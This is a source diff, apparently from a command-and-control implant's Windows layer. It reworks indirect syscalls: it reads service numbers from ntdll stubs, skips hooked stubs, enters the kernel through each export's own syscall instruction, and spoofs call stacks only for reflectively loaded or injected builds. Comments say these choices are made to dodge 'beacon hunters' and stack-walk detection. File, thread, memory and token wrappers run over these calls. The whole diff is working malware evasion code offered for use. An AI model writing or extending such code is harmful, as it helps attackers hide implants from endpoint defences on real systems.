@@ -27,6 +27,10 @@
 #include <stddef.h>
 #include <stdint.h>
 
+/* Image base symbol the PE linker provides; VirtualQuery on it reports whether
+ * this module's pages are still backed by a file. */
+extern IMAGE_DOS_HEADER __ImageBase;
+
 #if defined(_M_X64) || defined(__x86_64__)
 extern uint32_t c2_nt_invoke(uint32_t ssn, void *gadget, const uint64_t *args,
                              uint32_t nargs);
@@ -106,7 +110,8 @@ static const uint32_t g_hashes[C2_NT_COUNT] = {
 
 static uint32_t g_ssn[C2_NT_COUNT];
 static int g_have[C2_NT_COUNT];
-static uint8_t *g_gadget;
+static uint8_t *g_stub[C2_NT_COUNT];
+static uint8_t *g_gadget;  /* first syscall;ret under the export directory */
 static atomic_int g_state; /* 0 uninitialised, 1 resolving, 2 done */
 
 static uint32_t load_le32(const uint8_t *p) {
@@ -114,21 +119,39 @@ static uint32_t load_le32(const uint8_t *p) {
          ((uint32_t)p[3] << 24);
 }
 
-/* A clean x64 Nt stub starts with `mov r10, rcx; mov eax, imm32`. A hook has
- * replaced that prelude, so its immediate is not the service number. */
-static int read_ssn(void *ntdll, uint32_t hash, uint32_t *out) {
+/* A clean x64 Nt stub is `mov r10, rcx; mov eax, imm32; syscall; ret`. A hook
+ * replaces the prelude, so its immediate is not the service number. The
+ * returned address is the stub's own syscall instruction: entering the kernel
+ * there leaves the caller's return address inside the export that implements
+ * the call, so a stack walk matches the syscall to its function. */
+static int read_ssn(void *ntdll, uint32_t hash, uint32_t *out, uint8_t **stub) {
   const uint8_t *p = (const uint8_t *)c2_win_module_symbol_hash(ntdll, hash, 0);
   if (p == NULL)
     return -1;
   if (p[0] != 0x4c || p[1] != 0x8b || p[2] != 0xd1 || p[3] != 0xb8)
     return -1;
+  if (p[18] != 0x0f || p[19] != 0x05 || p[20] != 0xc3)
+    return -1;
   *out = load_le32(p + 4);
+  *stub = (uint8_t *)p + 18;
   return 0;
 }
 
-static uint8_t *find_syscall_gadget(void *base) {
+/* Whether ntdll's image pages still come from its file. A module loaded from
+ * memory has no file behind its pages, and a return address into it resolves
+ * to no module on disk for the tools that classify stack frames. */
+static int image_backed_from_disk(void *module) {
+  MEMORY_BASIC_INFORMATION mbi;
+  if (module == NULL || c2_wa.virtual_query == NULL)
+    return 0;
+  if (c2_wa.virtual_query(module, &mbi, sizeof(mbi)) == 0)
+    return 0;
+  return mbi.Type == MEM_IMAGE;
+}
+
+static uint8_t *find_syscall_gadget(void *ntdll) {
 #if defined(_M_X64) || defined(__x86_64__)
-  const uint8_t *image = (const uint8_t *)base;
+  const uint8_t *image = (const uint8_t *)ntdll;
   const IMAGE_DOS_HEADER *dos = (const IMAGE_DOS_HEADER *)image;
   if (dos->e_magic != IMAGE_DOS_SIGNATURE || dos->e_lfanew <= 0)
     return NULL;
@@ -136,28 +159,49 @@ static uint8_t *find_syscall_gadget(void *base) {
       (const IMAGE_NT_HEADERS *)(image + dos->e_lfanew);
   if (nt->Signature != IMAGE_NT_SIGNATURE)
     return NULL;
-  const IMAGE_SECTION_HEADER *sec = IMAGE_FIRST_SECTION(nt);
-  for (unsigned i = 0; i < nt->FileHeader.NumberOfSections; i++) {
-    if ((sec[i].Characteristics & IMAGE_SCN_MEM_EXECUTE) == 0)
+  const IMAGE_DATA_DIRECTORY *dir =
+      &nt->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_EXPORT];
+  if (dir->VirtualAddress == 0 || dir->Size < sizeof(IMAGE_EXPORT_DIRECTORY))
+    return NULL;
+  const IMAGE_EXPORT_DIRECTORY *exp =
+      (const IMAGE_EXPORT_DIRECTORY *)(image + dir->VirtualAddress);
+  if (exp->NumberOfNames == 0)
+    return NULL;
+  const uint16_t *ordinals =
+      (const uint16_t *)(image + exp->AddressOfNameOrdinals);
+  const uint32_t *functions =
+      (const uint32_t *)(image + exp->AddressOfFunctions);
+  for (uint32_t i = 0; i < exp->NumberOfNames; i++) {
+    if (ordinals[i] >= exp->NumberOfFunctions)
       continue;
-    size_t off = sec[i].VirtualAddress;
-    size_t len = sec[i].Misc.VirtualSize;
-    if (len == 0)
-      len = sec[i].SizeOfRawData;
-    if (off >= nt->OptionalHeader.SizeOfImage)
+    uint32_t rva = functions[ordinals[i]];
+    if (rva == 0 || rva >= nt->OptionalHeader.SizeOfImage)
       continue;
-    if (len > nt->OptionalHeader.SizeOfImage - off)
-      len = nt->OptionalHeader.SizeOfImage - off;
-    for (size_t j = 0; j + 3 <= len; j++) {
-      if (image[off + j] == 0x0f && image[off + j + 1] == 0x05 &&
-          image[off + j + 2] == 0xc3)
-        return (uint8_t *)(image + off + j);
-    }
+    const uint8_t *p = image + rva;
+    if (p[0] == 0x4c && p[1] == 0x8b && p[2] == 0xd1 && p[3] == 0xb8)
+      p += 8;
+    if (p[0] == 0x0f && p[1] == 0x05 && p[2] == 0xc3)
+      return (uint8_t *)p;
   }
 #else
-  (void)base;
+  (void)ntdll;
 #endif
   return NULL;
+}
+
+/* Prefer the call's own stub syscall so a stack walk matches the syscall to
+ * the export being called. A memory-mapped ntdll has no file behind its pages,
+ * so there a return address into a stub resolves to no module and the shared
+ * gadget is worse than the stub. */
+static uint8_t *stub_gadget(int which, void *ntdll) {
+  uint8_t *own = NULL;
+  if (which >= 0 && which < C2_NT_COUNT)
+    own = g_stub[which];
+  if (own != NULL && image_backed_from_disk(ntdll))
+    return own;
+  if (g_gadget == NULL)
+    g_gadget = find_syscall_gadget(ntdll);
+  return g_gadget;
 }
 
 int c2_win_syscall_init(void) {
@@ -182,15 +226,13 @@ int c2_win_syscall_init(void) {
     g_rtl_free = (c2_rtl_free_fn)c2_win_module_symbol_hash(
         ntdll, C2_HASH_RTLFREEUNICODESTRING, 0);
     for (int i = 0; i < C2_NT_COUNT; i++)
-      g_have[i] = read_ssn(ntdll, g_hashes[i], &g_ssn[i]) == 0;
+      g_have[i] = read_ssn(ntdll, g_hashes[i], &g_ssn[i], &g_stub[i]) == 0;
   }
   atomic_store_explicit(&g_state, 2, memory_order_release);
   return 0;
 }
 
 int c2_win_syscall_ready(void) {
-  if (g_gadget == NULL)
-    return 0;
   for (int i = 0; i < C2_NT_COUNT; i++) {
     /* Windows implements NtQuerySystemTime in user mode over KUSER_SHARED_DATA,
      * so that export has no SSN to read. Its wrapper falls back to Win32. */
@@ -203,22 +245,31 @@ int c2_win_syscall_ready(void) {
 }
 
 static uint32_t invoke(int which, const uint64_t *args, uint32_t nargs) {
-  if (!g_have[which] || g_gadget == NULL)
+  uint8_t *gadget;
+  if (!g_have[which] || g_stub[which] == NULL)
     return 0xc0000001u; /* STATUS_UNSUCCESSFUL */
+  gadget = stub_gadget(which, c2_win_module_find_hash(C2_HASH_MOD_NTDLL));
+  if (gadget == NULL)
+    return 0xc0000001u;
 #if defined(_M_X64) || defined(__x86_64__)
 #if defined(C2_AGENT_STACKSPOOF) && C2_AGENT_STACKSPOOF
-  {
+  /* The desync frame exists to replace a return address into memory with no
+   * file behind it. When this image came from disk, the real return address
+   * already resolves to an image-backed frame, so the synthetic ROP frames only
+   * add a jmp-gadget pivot that beacon hunters flag by signature. Spoofing is
+   * therefore limited to the reflectively loaded and injected forms. */
+  if (!image_backed_from_disk(&__ImageBase)) {
     c2_spoof_call call;
     uint32_t status = 0xc0000001u;
     call.ssn = g_ssn[which];
-    call.gadget = g_gadget;
+    call.gadget = gadget;
     call.args = args;
     call.nargs = nargs;
     if (c2_stackspoof_invoke(&call, &status))
       return status;
   }
 #endif
-  return c2_nt_invoke(g_ssn[which], g_gadget, args, nargs);
+  return c2_nt_invoke(g_ssn[which], gadget, args, nargs);
 #else
   (void)args;
   (void)nargs;
@@ -227,7 +278,7 @@ static uint32_t invoke(int which, const uint64_t *args, uint32_t nargs) {
 }
 
 void *c2_win_alloc(void *preferred, size_t size, uint32_t protect) {
-  if (g_have[C2_NT_ALLOC] && g_gadget != NULL) {
+  if (g_have[C2_NT_ALLOC] && g_stub[C2_NT_ALLOC] != NULL) {
     void *base = preferred;
     SIZE_T region = size;
     uint64_t args[6] = {
@@ -245,7 +296,7 @@ void *c2_win_alloc(void *preferred, size_t size, uint32_t protect) {
 }
 
 int c2_win_protect(void *base, size_t size, uint32_t protect, DWORD *old) {
-  if (g_have[C2_NT_PROTECT] && g_gadget != NULL) {
+  if (g_have[C2_NT_PROTECT] && g_stub[C2_NT_PROTECT] != NULL) {
     void *addr = base;
     SIZE_T region = size;
     uint32_t previous = 0;
@@ -267,7 +318,7 @@ int c2_win_protect(void *base, size_t size, uint32_t protect, DWORD *old) {
 }
 
 int c2_win_free(void *base) {
-  if (g_have[C2_NT_FREE] && g_gadget != NULL) {
+  if (g_have[C2_NT_FREE] && g_stub[C2_NT_FREE] != NULL) {
     void *addr = base;
     SIZE_T region = 0; /* MEM_RELEASE requires zero */
     uint64_t args[4] = {
@@ -282,7 +333,7 @@ int c2_win_free(void *base) {
 }
 
 void c2_win_sleep_ms(uint32_t ms) {
-  if (g_have[C2_NT_DELAY] && g_gadget != NULL) {
+  if (g_have[C2_NT_DELAY] && g_stub[C2_NT_DELAY] != NULL) {
     int64_t interval = -(int64_t)ms * 10000;
     uint64_t args[2] = {0, (uint64_t)(uintptr_t)&interval};
     if (invoke(C2_NT_DELAY, args, 2) == 0)
@@ -292,7 +343,7 @@ void c2_win_sleep_ms(uint32_t ms) {
 }
 
 int c2_win_query_process_basic(void *info, uint32_t len, uint32_t *returned) {
-  if (g_have[C2_NT_QUERY] && g_gadget != NULL) {
+  if (g_have[C2_NT_QUERY] && g_stub[C2_NT_QUERY] != NULL) {
     uint64_t args[5] = {
         (uint64_t)(uintptr_t)(HANDLE)-1, 0, (uint64_t)(uintptr_t)info, len,
         (uint64_t)(uintptr_t)returned,
@@ -346,7 +397,7 @@ enum {
 #define C2_STATUS_TIMEOUT 0x00000102u
 
 static int query_file(HANDLE file, void *info, uint32_t len, uint32_t cls) {
-  if (!g_have[C2_NT_QUERY_INFO] || g_gadget == NULL)
+  if (!g_have[C2_NT_QUERY_INFO] || g_stub[C2_NT_QUERY_INFO] == NULL)
     return -1;
   c2_io_status ios;
   uint64_t args[5] = {
@@ -360,7 +411,7 @@ static int query_file(HANDLE file, void *info, uint32_t len, uint32_t cls) {
 }
 
 static int set_file(HANDLE file, void *info, uint32_t len, uint32_t cls) {
-  if (!g_have[C2_NT_SET_INFO] || g_gadget == NULL)
+  if (!g_have[C2_NT_SET_INFO] || g_stub[C2_NT_SET_INFO] == NULL)
     return -1;
   c2_io_status ios;
   uint64_t args[5] = {
@@ -384,7 +435,7 @@ BOOL c2_win_read_file(HANDLE file, LPVOID buf, DWORD to_read, LPDWORD read,
     *read = 0;
     return TRUE;
   }
-  if (g_have[C2_NT_READ] && g_gadget != NULL) {
+  if (g_have[C2_NT_READ] && g_stub[C2_NT_READ] != NULL) {
     c2_io_status ios;
     uint64_t args[9] = {
         (uint64_t)(uintptr_t)file, 0,       0, 0, (uint64_t)(uintptr_t)&ios,
@@ -411,7 +462,7 @@ BOOL c2_win_write_file(HANDLE file, LPCVOID buf, DWORD to_write,
     *written = 0;
     return TRUE;
   }
-  if (g_have[C2_NT_WRITE] && g_gadget != NULL) {
+  if (g_have[C2_NT_WRITE] && g_stub[C2_NT_WRITE] != NULL) {
     c2_io_status ios;
     uint64_t args[9] = {
         (uint64_t)(uintptr_t)file, 0,        0, 0, (uint64_t)(uintptr_t)&ios,
@@ -428,7 +479,8 @@ BOOL c2_win_write_file(HANDLE file, LPCVOID buf, DWORD to_write,
 
 BOOL c2_win_set_file_pointer_ex(HANDLE file, LARGE_INTEGER distance,
                                 PLARGE_INTEGER new_pos, DWORD method) {
-  if (g_have[C2_NT_SET_INFO] && g_have[C2_NT_QUERY_INFO] && g_gadget != NULL) {
+  if (g_have[C2_NT_SET_INFO] && g_have[C2_NT_QUERY_INFO] &&
+      g_stub[C2_NT_SET_INFO] != NULL && g_stub[C2_NT_QUERY_INFO] != NULL) {
     if (method != FILE_BEGIN && method != FILE_CURRENT && method != FILE_END)
       return c2_wa.set_file_pointer_ex(file, distance, new_pos, method);
 
@@ -466,7 +518,7 @@ BOOL c2_win_set_file_pointer_ex(HANDLE file, LARGE_INTEGER distance,
 BOOL c2_win_get_file_size_ex(HANDLE file, PLARGE_INTEGER size) {
   if (size == NULL)
     return FALSE;
-  if (g_have[C2_NT_QUERY_INFO] && g_gadget != NULL) {
+  if (g_have[C2_NT_QUERY_INFO] && g_stub[C2_NT_QUERY_INFO] != NULL) {
     c2_file_standard_information si;
     if (query_file(file, &si, (uint32_t)sizeof(si),
                    C2_FILE_STANDARD_INFORMATION_CLASS) != 0)
@@ -478,7 +530,7 @@ BOOL c2_win_get_file_size_ex(HANDLE file, PLARGE_INTEGER size) {
 }
 
 BOOL c2_win_close_handle(HANDLE handle) {
-  if (g_have[C2_NT_CLOSE] && g_gadget != NULL) {
+  if (g_have[C2_NT_CLOSE] && g_stub[C2_NT_CLOSE] != NULL) {
     uint64_t args[1] = {(uint64_t)(uintptr_t)handle};
     return invoke(C2_NT_CLOSE, args, 1) == 0 ? TRUE : FALSE;
   }
@@ -486,7 +538,7 @@ BOOL c2_win_close_handle(HANDLE handle) {
 }
 
 BOOL c2_win_flush_instruction_cache(HANDLE process, PVOID base, SIZE_T size) {
-  if (g_have[C2_NT_FLUSH_ICACHE] && g_gadget != NULL) {
+  if (g_have[C2_NT_FLUSH_ICACHE] && g_stub[C2_NT_FLUSH_ICACHE] != NULL) {
     uint64_t args[3] = {
         (uint64_t)(uintptr_t)process,
         (uint64_t)(uintptr_t)base,
@@ -500,7 +552,7 @@ BOOL c2_win_flush_instruction_cache(HANDLE process, PVOID base, SIZE_T size) {
 void c2_win_get_system_time_as_file_time(LPFILETIME time) {
   if (time == NULL)
     return;
-  if (g_have[C2_NT_SYSTEM_TIME] && g_gadget != NULL) {
+  if (g_have[C2_NT_SYSTEM_TIME] && g_stub[C2_NT_SYSTEM_TIME] != NULL) {
     LARGE_INTEGER now;
     uint64_t args[1] = {(uint64_t)(uintptr_t)&now};
     if (invoke(C2_NT_SYSTEM_TIME, args, 1) == 0) {
@@ -513,7 +565,7 @@ void c2_win_get_system_time_as_file_time(LPFILETIME time) {
 }
 
 DWORD c2_win_wait_for_single_object(HANDLE handle, DWORD milliseconds) {
-  if (g_have[C2_NT_WAIT] && g_gadget != NULL) {
+  if (g_have[C2_NT_WAIT] && g_stub[C2_NT_WAIT] != NULL) {
     LARGE_INTEGER timeout;
     uint64_t timeout_ptr = 0;
     if (milliseconds != INFINITE) {
@@ -613,8 +665,8 @@ HANDLE c2_win_create_file_a(LPCSTR name, DWORD access, DWORD share,
         0x00800000u /* SESSION_AWARE */ | 0x00100000u /* SQOS/no-recall */)))
     return c2_wa.create_file_a(name, access, share, security, disposition,
                                flags, template_file);
-  if (!g_have[C2_NT_CREATE] || g_gadget == NULL || g_rtl_free == NULL ||
-      (g_rtl_path == NULL && g_rtl_path_status == NULL))
+  if (!g_have[C2_NT_CREATE] || g_stub[C2_NT_CREATE] == NULL ||
+      g_rtl_free == NULL || (g_rtl_path == NULL && g_rtl_path_status == NULL))
     return c2_wa.create_file_a(name, access, share, security, disposition,
                                flags, template_file);
 
@@ -673,7 +725,7 @@ HANDLE c2_win_create_file_a(LPCSTR name, DWORD access, DWORD share,
 }
 
 BOOL c2_win_delete_file_a(LPCSTR name) {
-  if (name == NULL || !g_have[C2_NT_DELETE] || g_gadget == NULL ||
+  if (name == NULL || !g_have[C2_NT_DELETE] || g_stub[C2_NT_DELETE] == NULL ||
       g_rtl_free == NULL || (g_rtl_path == NULL && g_rtl_path_status == NULL))
     return c2_wa.delete_file_a(name);
   c2_unicode_string nt;
@@ -691,8 +743,9 @@ BOOL c2_win_delete_file_a(LPCSTR name) {
 }
 
 DWORD c2_win_get_file_attributes_a(LPCSTR name) {
-  if (name == NULL || !g_have[C2_NT_QUERY_ATTR] || g_gadget == NULL ||
-      g_rtl_free == NULL || (g_rtl_path == NULL && g_rtl_path_status == NULL))
+  if (name == NULL || !g_have[C2_NT_QUERY_ATTR] ||
+      g_stub[C2_NT_QUERY_ATTR] == NULL || g_rtl_free == NULL ||
+      (g_rtl_path == NULL && g_rtl_path_status == NULL))
     return c2_wa.get_file_attributes_a(name);
   c2_unicode_string nt;
   WCHAR wide[1024];
@@ -740,8 +793,8 @@ int c2_win_stat_file(const char *path, c2_win_file_stat *out) {
   if (path == NULL || out == NULL)
     return -1;
   memset(out, 0, sizeof(*out));
-  if (!g_have[C2_NT_QUERY_ATTR] || g_gadget == NULL || g_rtl_free == NULL ||
-      (g_rtl_path == NULL && g_rtl_path_status == NULL))
+  if (!g_have[C2_NT_QUERY_ATTR] || g_stub[C2_NT_QUERY_ATTR] == NULL ||
+      g_rtl_free == NULL || (g_rtl_path == NULL && g_rtl_path_status == NULL))
     return -1;
   c2_unicode_string nt;
   WCHAR wide[1024];
@@ -791,7 +844,8 @@ static int wide_to_ansi(const WCHAR *wide, size_t chars, char *out,
 int c2_win_list_dir(const char *path, c2_win_dir_name_cb cb, void *ctx) {
   if (path == NULL || cb == NULL)
     return -1;
-  if (!g_have[C2_NT_QUERY_DIR] || !g_have[C2_NT_CREATE] || g_gadget == NULL ||
+  if (!g_have[C2_NT_QUERY_DIR] || !g_have[C2_NT_CREATE] ||
+      g_stub[C2_NT_QUERY_DIR] == NULL || g_stub[C2_NT_CREATE] == NULL ||
       g_rtl_free == NULL || (g_rtl_path == NULL && g_rtl_path_status == NULL))
     return -1;
 
@@ -887,7 +941,7 @@ HANDLE c2_win_create_thread(LPSECURITY_ATTRIBUTES security, SIZE_T stack,
                             LPTHREAD_START_ROUTINE start, LPVOID arg,
                             DWORD flags, LPDWORD thread_id) {
   if (security != NULL || start == NULL || flags != 0 || thread_id != NULL ||
-      !g_have[C2_NT_CREATE_THREAD] || g_gadget == NULL)
+      !g_have[C2_NT_CREATE_THREAD] || g_stub[C2_NT_CREATE_THREAD] == NULL)
     return c2_wa.create_thread(security, stack, start, arg, flags, thread_id);
 
   HANDLE thread = NULL;
@@ -911,7 +965,7 @@ HANDLE c2_win_create_thread(LPSECURITY_ATTRIBUTES security, SIZE_T stack,
 
 BOOL c2_win_create_directory_a(LPCSTR path, LPSECURITY_ATTRIBUTES security) {
   if (path == NULL || security != NULL || !g_have[C2_NT_CREATE] ||
-      g_gadget == NULL || g_rtl_free == NULL ||
+      g_stub[C2_NT_CREATE] == NULL || g_rtl_free == NULL ||
       (g_rtl_path == NULL && g_rtl_path_status == NULL))
     return c2_wa.create_directory_a(path, security);
   HANDLE dir = INVALID_HANDLE_VALUE;
@@ -936,8 +990,8 @@ typedef struct {
 BOOL c2_win_move_file_ex_a(LPCSTR from, LPCSTR to, DWORD flags) {
   if (from == NULL || to == NULL ||
       (flags & ~(DWORD)MOVEFILE_REPLACE_EXISTING) != 0 ||
-      !g_have[C2_NT_SET_INFO] || g_gadget == NULL || g_rtl_free == NULL ||
-      (g_rtl_path == NULL && g_rtl_path_status == NULL))
+      !g_have[C2_NT_SET_INFO] || g_stub[C2_NT_SET_INFO] == NULL ||
+      g_rtl_free == NULL || (g_rtl_path == NULL && g_rtl_path_status == NULL))
     return c2_wa.move_file_ex_a(from, to, flags);
 
   HANDLE src = c2_win_create_file_a(
@@ -976,7 +1030,7 @@ BOOL c2_win_move_file_ex_a(LPCSTR from, LPCSTR to, DWORD flags) {
 
 int c2_win_token_elevated(void) {
   if (!g_have[C2_NT_OPEN_TOKEN] || !g_have[C2_NT_QUERY_TOKEN] ||
-      g_gadget == NULL)
+      g_stub[C2_NT_OPEN_TOKEN] == NULL || g_stub[C2_NT_QUERY_TOKEN] == NULL)
     return -1;
   HANDLE token = NULL;
   uint64_t oargs[3] = {(uint64_t)(uintptr_t)(HANDLE)-1, TOKEN_QUERY,
